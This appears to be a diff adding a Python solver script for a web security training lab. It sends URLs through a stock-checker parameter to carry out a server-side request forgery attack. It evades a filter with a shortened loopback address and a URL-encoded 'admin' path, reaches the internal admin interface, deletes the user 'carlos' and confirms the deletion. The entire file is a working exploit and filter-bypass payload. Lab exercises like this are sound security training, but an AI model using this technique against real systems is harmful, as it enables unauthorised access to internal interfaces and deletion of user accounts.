@@ -1,0 +1,37 @@
+import requests
+
+session = requests.session()
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+stock_url = f"{base_url}/product/stock"
+
+
+def stock_fetch(url):
+    """Send a URL through the stock checker. Returns None if the request fails."""
+    try:
+        return session.post(stock_url, data={'stockApi': url}, timeout=10)
+    except requests.RequestException as e:
+        print(f"[*] Request failed: {e}")
+        return None
+
+ADMIN_URL = "http://127.1/%61dmin"
+DELETE_URL = "http://127.1/%61dmin/delete?username=carlos"
+
+
+admin_before = stock_fetch(ADMIN_URL)
+if admin_before is None or 'carlos' not in admin_before.text:
+    status = admin_before.status_code if admin_before is not None else "no response"
+    print(f"[*] Admin page not reached. HTTP status: {status}")
+    exit(1)
+print(f"[*] Reached admin interface. HTTP status: {admin_before.status_code}")
+
+
+delete = stock_fetch(DELETE_URL)
+print(f"[*] Delete request status: {delete.status_code if delete is not None else 'request failed'}")
+
+admin_after = stock_fetch(ADMIN_URL)
+if admin_after is None or 'carlos' in admin_after.text:
+    print("[*] Confirmation failed: carlos is still listed.")
+    exit(1)
+
+print("[*] Confirmed: carlos is no longer listed in the admin interface.")
+print("[*] Check the lab banner to confirm it is solved.")
